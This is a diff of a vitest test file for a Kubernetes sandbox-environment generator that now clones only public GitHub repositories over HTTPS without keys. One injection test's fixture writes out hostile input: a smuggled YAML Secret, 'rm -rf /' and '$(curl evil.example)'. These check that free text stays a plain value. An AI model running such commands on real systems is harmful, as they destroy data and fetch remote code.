@@ -1,21 +1,28 @@
 import { describe, expect, it } from "vitest";
 import { parseAllDocuments } from "yaml";
+import { createHash } from "node:crypto";
 import {
   ENVIRONMENT_LABEL,
   FINGERPRINT_ANNOTATION,
+  GENERATOR_VERSION,
   GenerationRefused,
   generateEnvironmentFiles,
   generatedObjects,
   literalEnvValue,
+  settingsFingerprint,
 } from "./generate.js";
 import { parseSandboxEnvironmentPlatform } from "./platform.js";
-import { environmentNames, parseEnvironmentSettings, profileFromSettings } from "./settings.js";
+import { environmentNames, parseEnvironmentSettings, profileFromSettings, type RepoVisibility } from "./settings.js";
 import { tarArchive } from "./tar.js";
-import { TEST_CLAW_ORG, TEST_CLUSTER, TEST_LISTS, TEST_PLATFORM_FILE, testSettings } from "./test-fixtures.js";
+import { TEST_CLAW_ORG, TEST_CLUSTER, TEST_LISTS, TEST_PLATFORM_FILE, TEST_VISIBILITY, testSettings } from "./test-fixtures.js";
 
 type Json = Record<string, any>;
 
-const generate = (overrides = {}) => generateEnvironmentFiles({ settings: testSettings(overrides), lists: TEST_LISTS, cluster: TEST_CLUSTER, requestId: "req-1" });
+const generate = (overrides = {}, visibility: RepoVisibility = TEST_VISIBILITY) =>
+  generateEnvironmentFiles({ settings: testSettings(overrides), lists: TEST_LISTS, cluster: TEST_CLUSTER, visibility, requestId: "req-1" });
+
+/** Settings whose main repository is public on GitHub (TEST_VISIBILITY), so it is on the disk and extra build commands run in it. */
+const PUBLIC_MAIN = { repos: [{ url: "https://github.com/acme-org/shared-lib.git", branch: "main", access: "r" as const }] };
 
 const objectOf = (set: ReturnType<typeof generate>, kind: string): Json => {
   const found = generatedObjects(set).filter((entry) => entry.object["kind"] === kind);
@@ -214,10 +221,32 @@ describe("generated files", () => {
     }
   });
 
-  it("gives the same bytes for the same settings, and another fingerprint for another setting", () => {
+  it("gives the same bytes for the same settings, and another fingerprint for another setting or another disk", () => {
     expect(generate()).toEqual(generate());
     expect(generate({ warmCount: 2 }).fingerprint).not.toBe(generate().fingerprint);
     expect(generate({ network: "none" }).fingerprint).not.toBe(generate().fingerprint);
+    // the same settings, with the shared library private now: it leaves the disk, so the files are others
+    expect(generate({}, new Map([["github.com/acme-org/shared-lib", "private"]])).fingerprint).not.toBe(generate().fingerprint);
+    // an answer about a repository that is not in the request changes nothing
+    expect(generate({}, new Map([...TEST_VISIBILITY, ["github.com/acme-org/other", "public"]]))).toEqual(generate());
+  });
+
+  it("puts the generator's version in the fingerprint", () => {
+    const input = { settings: testSettings(), lists: TEST_LISTS, cluster: TEST_CLUSTER, visibility: TEST_VISIBILITY };
+    // the same value as the generator's, keys in order and nothing left out
+    const sorted = (value: unknown): unknown =>
+      Array.isArray(value)
+        ? value.map(sorted)
+        : value && typeof value === "object"
+          ? Object.fromEntries(Object.entries(value).filter(([, v]) => v !== undefined).sort(([a], [b]) => (a < b ? -1 : a > b ? 1 : 0)).map(([k, v]) => [k, sorted(v)]))
+          : value;
+    const fingerprint = (version: number): string => {
+      const text = JSON.stringify(sorted({ v: version, settings: input.settings, lists: input.lists, cluster: input.cluster, onDisk: ["github.com/acme-org/shared-lib"] }));
+      return createHash("sha256").update(text, "utf8").digest("hex");
+    };
+    expect(GENERATOR_VERSION).toBe(7);
+    expect(settingsFingerprint(input)).toBe(fingerprint(GENERATOR_VERSION));
+    expect(fingerprint(GENERATOR_VERSION - 1)).not.toBe(settingsFingerprint(input));
   });
 
   it("writes one object per file, each in the fixed namespace with the fingerprint and the environment label", () => {
@@ -293,28 +322,23 @@ describe("generated files", () => {
     expect(objectOf(set, "SandboxWarmPool").spec).toEqual({ replicas: 1, sandboxTemplateRef: { name: "acme-web-workspace-template" } });
   });
 
-  it("names the git keys' Secrets, mounted by the clone step alone, and holds no key: the build step has the disk and nothing more", () => {
+  it("names no Secret and holds no key: the clone step has the disk and a memory folder, the build step the disk and nothing more", () => {
     const set = generate();
     const job = objectOf(set, "Job");
     const pod = job.spec.template.spec;
-    expect(generatedObjects(set).flatMap(({ object }) => secretRefs(object))).toEqual([".spec.template.spec.volumes[2].secret", ".spec.template.spec.volumes[3].secret"]);
+    expect(generatedObjects(set).flatMap(({ object }) => secretRefs(object))).toEqual([]);
     expect(generatedObjects(set).map(({ object }) => object["kind"])).not.toContain("Secret");
-    const key = (index: number, secretName: string, item: string): Json => ({ name: `git-key-${index}`, secret: { secretName, defaultMode: 0o400, items: [{ key: item, path: "private_key" }] } });
     expect(pod.volumes).toEqual([
       { name: "workspace", persistentVolumeClaim: { claimName: "acme-web-golden-pvc" } },
       { name: "clone-home", emptyDir: { medium: "Memory", sizeLimit: "16Mi" } },
-      key(0, "example-git-key", "privateKey"),
-      key(1, "github-key", "id_rsa"),
     ]);
     const clone = pod.initContainers[0];
     const build = pod.containers[0];
     expect(clone.volumeMounts).toEqual([
       { name: "workspace", mountPath: "/home/nixuser/workspace" },
       { name: "clone-home", mountPath: "/tmp/clone-home" },
-      { name: "git-key-0", mountPath: "/tmp/git-keys/ssh.git.example.net", readOnly: true },
-      { name: "git-key-1", mountPath: "/tmp/git-keys/ssh.github.com", readOnly: true },
     ]);
-    expect(clone.env.map((entry: Json) => entry.name)).toEqual(["BUILD_REPOS", "BUILD_KNOWN_HOSTS", "BUILD_GIT_PROXY"]);
+    expect(clone.env.map((entry: Json) => entry.name)).toEqual(["BUILD_REPOS", "BUILD_GIT_PROXY"]);
     expect(pod.initContainers).toHaveLength(1);
     expect(pod.containers).toHaveLength(1);
     expect(build.volumeMounts).toEqual([{ name: "workspace", mountPath: "/home/nixuser/workspace" }]);
@@ -329,47 +353,95 @@ describe("generated files", () => {
     expect(job.spec.template.metadata.labels).toEqual({ [ENVIRONMENT_LABEL]: "acme-web", "app.kubernetes.io/component": "golden-builder", "example.com/egress": "bake" });
     expect(build.securityContext.runAsNonRoot).toBe(true);
     expect(clone.securityContext.runAsNonRoot).toBe(true);
-    // no DNS and no address of a git host: ssh hands the proxy a name, and the proxy looks it up
+    // no DNS and no address of a git host: git hands the proxy a name, and the proxy looks it up
     expect(pod.dnsPolicy).toBe("None");
     expect(pod.dnsConfig).toEqual({ nameservers: ["127.0.0.1"] });
     expect(pod.hostAliases).toBeUndefined();
   });
 
-  it("gives a builder the key of its own git hosts only, and a sandbox none", () => {
-    const set = generate({ repos: [{ url: "https://github.com/acme-org/shared-lib.git", branch: "main", access: "r" }] });
+  it("clones only the public GitHub repositories, over HTTPS with no login, and leaves the request's own address on the disk", () => {
+    const set = generate();
     const pod = objectOf(set, "Job").spec.template.spec;
-    expect(pod.volumes.flatMap((volume: Json) => volume.secret?.secretName ?? [])).toEqual(["github-key"]);
-    expect(pod.initContainers[0].env.find((entry: Json) => entry.name === "BUILD_KNOWN_HOSTS").value).not.toContain("git.example.net");
-    expect(JSON.stringify(objectOf(set, "SandboxTemplate"))).not.toContain("ssh.github.com");
-  });
-
-  it("clones only the profile's repositories, over ssh on port 443, and leaves the request's own address on the disk", () => {
-    const pod = objectOf(generate(), "Job").spec.template.spec;
     const cloneEnv = Object.fromEntries(pod.initContainers[0].env.map((entry: Json) => [entry.name, entry.value]));
-    expect(cloneEnv["BUILD_REPOS"]).toBe(
-      [
-        "web|main|ssh://git@ssh.git.example.net:443/acme/web.git|ssh://git@ssh.git.example.net/acme/web.git",
-        "shared|release/1.x|ssh://git@ssh.github.com:443/acme-org/shared-lib.git|https://github.com/acme-org/shared-lib.git",
-      ].join("\n"),
-    );
-    expect(cloneEnv["BUILD_KNOWN_HOSTS"]).toBe(
-      [...TEST_CLUSTER.builderGitHosts["git.example.net"]!.knownHosts, ...TEST_CLUSTER.builderGitHosts["github.com"]!.knownHosts].join("\n"),
-    );
+    // the main repository is on a Bitbucket server: off the disk
+    expect(cloneEnv["BUILD_REPOS"]).toBe("shared|release/1.x|https://github.com/acme-org/shared-lib.git|https://github.com/acme-org/shared-lib.git");
     expect(cloneEnv["BUILD_GIT_PROXY"]).toBe("192.0.2.12:3134");
     const buildEnv = Object.fromEntries(pod.containers[0].env.map((entry: Json) => [entry.name, entry.value]));
-    expect(buildEnv["BUILD_FOLDERS"]).toBe("web shared");
+    expect(buildEnv["BUILD_FOLDERS"]).toBe("shared");
     expect(buildEnv["BUILD_MAIN_FOLDER"]).toBe("web");
     const script: string = pod.initContainers[0].command[2];
-    for (const setting of ["credential.helper=", "protocol.allow=never", "protocol.ssh.allow=always", "core.hooksPath=/dev/null", "core.fsmonitor=false"]) {
+    for (const setting of ["credential.helper=", "protocol.allow=never", "protocol.https.allow=always", "http.followRedirects=false", "core.hooksPath=/dev/null", "core.fsmonitor=false"]) {
       expect(script).toContain(`-c ${setting}`);
     }
-    expect(script).toContain("StrictHostKeyChecking yes");
-    expect(script).not.toContain("acme");
+    expect(script).not.toMatch(/ssh|acme/i);
+    expect(set.offDisk).toEqual([{ repo: "git.example.net/acme/web", folder: "web", reason: "bitbucket" }]);
+  });
+
+  it("clones a repository typed in another form from GitHub's own address, and keeps the typed one as the disk's origin", () => {
+    const set = generate({ repos: [{ url: "git@github.com:Acme-Org/Shared-Lib.git", branch: "main", access: "r" }] }, new Map([["github.com/acme-org/shared-lib", "public"]]));
+    const cloneEnv = Object.fromEntries(objectOf(set, "Job").spec.template.spec.initContainers[0].env.map((entry: Json) => [entry.name, entry.value]));
+    expect(cloneEnv["BUILD_REPOS"]).toBe("shared-lib|main|https://github.com/acme-org/shared-lib.git|git@github.com:Acme-Org/Shared-Lib.git");
+    expect(set.offDisk).toEqual([]);
+  });
+
+  it("leaves a private and a Bitbucket repository off the builder and the snapshot, says so in the notes, and is not refused for them", () => {
+    const set = generate({}, new Map([["github.com/acme-org/shared-lib", "private"]]));
+    const pod = objectOf(set, "Job").spec.template.spec;
+    const cloneEnv = Object.fromEntries(pod.initContainers[0].env.map((entry: Json) => [entry.name, entry.value]));
+    expect(cloneEnv["BUILD_REPOS"]).toBe("");
+    expect(Object.fromEntries(pod.containers[0].env.map((entry: Json) => [entry.name, entry.value]))["BUILD_FOLDERS"]).toBe("");
+    expect(set.offDisk).toEqual([
+      { repo: "git.example.net/acme/web", folder: "web", reason: "bitbucket" },
+      { repo: "github.com/acme-org/shared-lib", folder: "shared", reason: "private" },
+    ]);
+    // the snapshot is of the disk, which then holds no code; the profile still lists both, so each sandbox clones them
+    expect(objectOf(set, "VolumeSnapshot").spec.source.persistentVolumeClaimName).toBe("acme-web-golden-pvc");
+    const notes = linesOf(set, "apply-notes.md")!;
+    expect(notes).toContain("Nothing: no repository of this environment is public on GitHub, so the disk holds no code.");
+    expect(notes).toContain("- git.example.net/acme/web, in `web`: it is on Bitbucket");
+    expect(notes).toContain("- github.com/acme-org/shared-lib, in `shared`: GitHub does not show it to somebody who is not signed in: it is private");
+  });
+
+  it("is made only once GitHub has said whether each repository is public", () => {
+    const refusal = (() => {
+      try {
+        generate({}, new Map());
+      } catch (err) {
+        return err;
+      }
+    })();
+    expect(refusal).toBeInstanceOf(GenerationRefused);
+    expect((refusal as GenerationRefused).problems.join("\n")).toContain("GitHub did not say whether github.com/acme-org/shared-lib is public");
+  });
+
+  it("refuses an install step and extra build commands for a repository that is not on the disk", () => {
+    const refused = (overrides: object, visibility?: RepoVisibility): string[] => {
+      try {
+        generate(overrides, visibility);
+        return [];
+      } catch (err) {
+        if (err instanceof GenerationRefused) return err.problems;
+        throw err;
+      }
+    };
+    // the main repository (web) is on a Bitbucket server; a step's folders are under it
+    expect(refused({ steps: [{ type: "install", packages: ["apps/site"] }] })).toEqual([
+      "steps.0: installs packages in web, which is not on the disk (it is on Bitbucket). Packages are installed only for a repository on the disk; remove this step",
+    ]);
+    expect(refused({ steps: [{ type: "install", packages: ["../shared"], cmd: "npm i" }] }).join("\n")).toContain("steps.0: installs packages in web");
+    expect(refused({ extraBuildCommands: "npm run build" })).toEqual([
+      "extraBuildCommands: they run in the main repository, which is not on the disk (it is on Bitbucket). Remove them, or run the command in a boot step",
+    ]);
+    // a step for the public repository's folder is made, and refused once that one is private
+    expect(refused({ steps: [{ type: "install", packages: ["../shared"] }] })).toEqual([]);
+    expect(refused({ steps: [{ type: "install", packages: ["../shared"] }] }, new Map([["github.com/acme-org/shared-lib", "private"]]))).toEqual([
+      "steps.0: installs packages in shared, which is not on the disk (GitHub does not show it to somebody who is not signed in: it is private). Packages are installed only for a repository on the disk; remove this step",
+    ]);
   });
 
   it("keeps free text as a value: it cannot add a field, an object or a script line", () => {
     const hostile = 'echo hi\n---\napiVersion: v1\nkind: Secret\nmetadata: {name: x}\n"; rm -rf / #\n$(curl evil.example)';
-    const set = generate({ extraBuildCommands: hostile, description: "a: b\n---\nkind: Secret", env: [{ name: "NOTE", value: "x\"\n  - name: HTTPS_PROXY" }] });
+    const set = generate({ ...PUBLIC_MAIN, extraBuildCommands: hostile, description: "a: b\n---\nkind: Secret", env: [{ name: "NOTE", value: "x\"\n  - name: HTTPS_PROXY" }] });
     expect(generatedObjects(set).map((entry) => entry.object["kind"])).toEqual([
       "PersistentVolumeClaim", "Job", "VolumeSnapshot", "ConfigMap", "SandboxTemplate", "SandboxWarmPool",
     ]);
@@ -400,7 +472,7 @@ describe("generated files", () => {
 
   it("writes text with a tab or an accent on one quoted line: the deploy tool's reader refuses a block that starts with a tab", () => {
     const typed = "\tmake all\n\techo é ✓ 🙂\n  indented";
-    const set = generate({ extraBuildCommands: typed });
+    const set = generate({ ...PUBLIC_MAIN, extraBuildCommands: typed });
     const build = objectOf(set, "Job").spec.template.spec.containers[0];
     expect(build.env.find((entry: Json) => entry.name === "EXTRA_BUILD_COMMANDS").value).toBe(typed);
     const job = set.files.find((file) => file.path.endsWith("Job.acme-web-golden-builder.yaml"))!.content;
@@ -447,20 +519,47 @@ describe("generated files", () => {
     expect(notes).toContain("- The builder: `example.com/egress: bake`, port 3134.");
     expect(notes).toContain("Ruby, Rust and Python packages");
     expect(linesOf(generate({ network: "none" }), "apply-notes.md")).toContain("- The sandboxes: `example.com/egress: git`, port 3131 of the gatekeeper, which lets nothing through.");
-    expect(notes).toContain("Secret `github-key`, item `id_rsa`, for github.com");
-    // whose environment it is, and what its disk will hold
-    expect(notes).toContain(`Claw org \`${TEST_CLAW_ORG}\`. Its disk will hold the code of these repositories`);
+    // whose environment it is, what its disk holds, and what each sandbox clones itself
+    expect(notes).toContain(`Claw org \`${TEST_CLAW_ORG}\`. Every sandbox of this environment can read the code of these repositories`);
     expect(at("- git.example.net/acme/web, branch `main`, read and write: its sandboxes can push to it\n- github.com/acme-org/shared-lib, branch `release/1.x`, read only")).toBeLessThan(at("## Add and apply, in this order"));
-    expect(notes).toContain("`clone` runs first and is the only one with the git key");
-    expect(notes).not.toMatch(/build note|verb `get` on `jobs`/i);
+    expect(at("On the disk, cloned by the builder, with their npm packages installed:\n\n- github.com/acme-org/shared-lib, in `shared`")).toBeLessThan(at("## Add and apply, in this order"));
+    expect(notes).toContain("Each sandbox clones these when it starts, through the git gateway, which holds the organization's own login; no package is installed for them in advance:\n\n- git.example.net/acme/web, in `web`: it is on Bitbucket");
+    expect(notes).toContain("`clone` runs first and is the only one with git.");
+    expect(notes).not.toMatch(/build note|verb `get` on `jobs`|Once per cluster/i);
   });
 
-  it("refuses a repository on a git host the gateway does not serve or with no builder key", () => {
-    expect(() => generate({ repos: [{ url: "https://gitlab.example.org/acme/web.git", branch: "main", access: "r" }] })).toThrow(GenerationRefused);
-    const { "github.com": _github, ...builderGitHosts } = TEST_CLUSTER.builderGitHosts;
-    expect(() => generateEnvironmentFiles({ settings: testSettings(), lists: TEST_LISTS, cluster: { ...TEST_CLUSTER, builderGitHosts }, requestId: "req-1" })).toThrow(
-      "your organization has no builder key for github.com",
-    );
+  it("refuses a repository on a git host the gateway does not serve", () => {
+    expect(() => generate({ repos: [{ url: "https://gitlab.example.org/acme/web.git", branch: "main", access: "r" }] })).toThrow("the git gateway does not serve gitlab.example.org");
+  });
+
+  it("names nothing to sign in with in any file: no Secret, no ssh, no key, no token, no private key", () => {
+    // the only places these words may stand, each a fixed text of the generator and none a login
+    const allowed = [
+      // the pod field that keeps the cluster's own login out of a pod
+      /automountServiceAccountToken: false/g,
+      // a sandbox's git sends these address forms to the gateway (gitAddressStarts)
+      /GIT_CONFIG_KEY_\d+/g,
+      /ssh:\/\/git@github\.com\//g,
+      /ssh:\/\/git@ssh\.git\.example\.net\//g,
+      // a YAML list item of a ConfigMap, a CA and a toleration: the field is named "key"
+      /^\s*- key: (?:prebake\.sh|ca\.crt|workload)$/gm,
+      /^\s*key: ca\.crt$/gm,
+      // the build step refuses a disk with an .ssh folder or a key file on it
+      /an \.ssh folder is on this disk/g,
+      /a key file is on this disk/g,
+      // the boot script's own note: a sandbox's git goes through the gateway
+      /no key in this sandbox/g,
+      /\$WORKSPACE\/\.ssh/g,
+    ];
+    for (const visibility of [TEST_VISIBILITY, new Map([["github.com/acme-org/shared-lib", "private"]])] as RepoVisibility[]) {
+      for (const network of ["package-sites", "none"] as const) {
+        const set = generate({ network }, visibility);
+        for (const file of set.files) {
+          const rest = allowed.reduce((text, pattern) => text.replace(pattern, ""), file.content);
+          expect(rest.match(/secret|ssh|\bkey|token|BEGIN/gi) ?? [], file.path).toEqual([]);
+        }
+      }
+    }
   });
 });
 
